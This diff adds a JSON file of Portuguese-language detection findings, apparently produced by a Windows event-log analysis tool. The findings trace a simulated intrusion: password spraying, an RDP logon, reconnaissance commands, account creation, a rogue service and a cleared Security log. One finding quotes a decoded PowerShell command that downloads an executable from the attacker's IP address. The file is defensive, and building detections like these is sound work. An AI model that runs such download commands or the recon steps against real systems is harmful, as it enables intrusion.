@@ -1,0 +1,163 @@
+[
+  {
+    "regra": "R07",
+    "titulo": "Serviço instalado: PDFReaderUpdate",
+    "severidade": "baixa",
+    "inicio_utc": "2026-11-20T15:20:44.893676+00:00",
+    "tecnicas": [
+      "T1543.003"
+    ],
+    "registros": [
+      "System#9120"
+    ],
+    "descricao": "Serviço PDFReaderUpdate instalado (evento 7045) com o binário \"C:\\Program Files\\PDFReader\\updater.exe\" /service, início demand start, executando como LocalSystem."
+  },
+  {
+    "regra": "R01",
+    "titulo": "Tentativas de força bruta a partir de 203.0.113.45",
+    "severidade": "alta",
+    "inicio_utc": "2026-11-21T02:10:03.386741+00:00",
+    "tecnicas": [
+      "T1110.003"
+    ],
+    "registros": [
+      "Security#48215",
+      "Security#48216",
+      "Security#48217",
+      "Security#48218",
+      "Security#48219",
+      "Security#48220",
+      "Security#48221",
+      "Security#48222",
+      "Security#48223",
+      "Security#48224",
+      "Security#48225",
+      "Security#48226",
+      "Security#48227",
+      "Security#48228",
+      "Security#48229",
+      "Security#48230",
+      "Security#48231",
+      "Security#48232",
+      "Security#48233",
+      "Security#48234",
+      "Security#48235",
+      "Security#48236",
+      "Security#48237",
+      "Security#48238",
+      "Security#48239",
+      "Security#48240",
+      "Security#48241",
+      "Security#48242",
+      "Security#48243",
+      "Security#48244",
+      "Security#48245",
+      "Security#48246",
+      "Security#48247",
+      "Security#48248"
+    ],
+    "descricao": "34 falhas de logon (evento 4625) vindas de 203.0.113.45 em 135 segundos, contra 5 conta(s): admin, administrador, backup, financeiro, suporte. Motivos: 19x senha incorreta, 15x usuário inexistente. O uso de várias contas aponta para password spraying."
+  },
+  {
+    "regra": "R02",
+    "titulo": "Logon bem-sucedido de 203.0.113.45 após as falhas",
+    "severidade": "critica",
+    "inicio_utc": "2026-11-21T02:12:32.192732+00:00",
+    "tecnicas": [
+      "T1078",
+      "T1133"
+    ],
+    "registros": [
+      "Security#48249"
+    ],
+    "descricao": "A conta WS-FIN-07\\suporte entrou com sucesso (evento 4624, logon tipo 10: remoto interativo (RDP)) a partir de 203.0.113.45, o mesmo endereço das tentativas de força bruta. Workstation informada: WIN-ATK01. LogonId: 0x5A3F21."
+  },
+  {
+    "regra": "R03",
+    "titulo": "Comandos de reconhecimento do sistema",
+    "severidade": "media",
+    "inicio_utc": "2026-11-21T02:16:30.586793+00:00",
+    "tecnicas": [
+      "T1033",
+      "T1087.001",
+      "T1069.001",
+      "T1016",
+      "T1082"
+    ],
+    "registros": [
+      "Security#48252",
+      "Security#48253",
+      "Security#48254",
+      "Security#48255",
+      "Security#48256"
+    ],
+    "descricao": "5 comando(s) de reconhecimento executados pela(s) conta(s) suporte: whoami /all; net user; net localgroup administradores; ipconfig /all; systeminfo."
+  },
+  {
+    "regra": "R04",
+    "titulo": "PowerShell com comando codificado em Base64",
+    "severidade": "critica",
+    "inicio_utc": "2026-11-21T02:19:05.623064+00:00",
+    "tecnicas": [
+      "T1059.001",
+      "T1027",
+      "T1105"
+    ],
+    "registros": [
+      "Security#48257"
+    ],
+    "descricao": "A conta suporte executou PowerShell com -EncodedCommand. Conteúdo decodificado: `Invoke-WebRequest -Uri http://203.0.113.45/u.exe -OutFile C:\\ProgramData\\u.exe`. O comando decodificado baixa um arquivo da internet."
+  },
+  {
+    "regra": "R05",
+    "titulo": "Conta local criada: svc_backup",
+    "severidade": "alta",
+    "inicio_utc": "2026-11-21T02:20:10.211694+00:00",
+    "tecnicas": [
+      "T1136.001"
+    ],
+    "registros": [
+      "Security#48258"
+    ],
+    "descricao": "A conta suporte criou a conta local svc_backup (evento 4720)."
+  },
+  {
+    "regra": "R06",
+    "titulo": "Inclusão no grupo Administradores",
+    "severidade": "alta",
+    "inicio_utc": "2026-11-21T02:20:30.036745+00:00",
+    "tecnicas": [
+      "T1098"
+    ],
+    "registros": [
+      "Security#48260"
+    ],
+    "descricao": "A conta suporte adicionou S-1-5-21-3623811015-3361044348-30300820-1012 ao grupo local Administradores (evento 4732)."
+  },
+  {
+    "regra": "R07",
+    "titulo": "Serviço instalado: WinUpdateSvc",
+    "severidade": "alta",
+    "inicio_utc": "2026-11-21T02:22:40.506682+00:00",
+    "tecnicas": [
+      "T1543.003"
+    ],
+    "registros": [
+      "System#9121"
+    ],
+    "descricao": "Serviço WinUpdateSvc instalado (evento 7045) com o binário C:\\ProgramData\\u.exe, início auto start, executando como LocalSystem. O binário está numa pasta onde qualquer usuário pode gravar, o que é incomum para serviço legítimo."
+  },
+  {
+    "regra": "R08",
+    "titulo": "Log Security apagado",
+    "severidade": "alta",
+    "inicio_utc": "2026-11-21T02:24:55.738315+00:00",
+    "tecnicas": [
+      "T1070.001"
+    ],
+    "registros": [
+      "Security#48261"
+    ],
+    "descricao": "O log Security foi limpo pela conta suporte (evento 1102). Limpar o log é uma forma comum de apagar vestígios; se a coleta dependesse só do log local, os eventos anteriores teriam se perdido."
+  }
+]
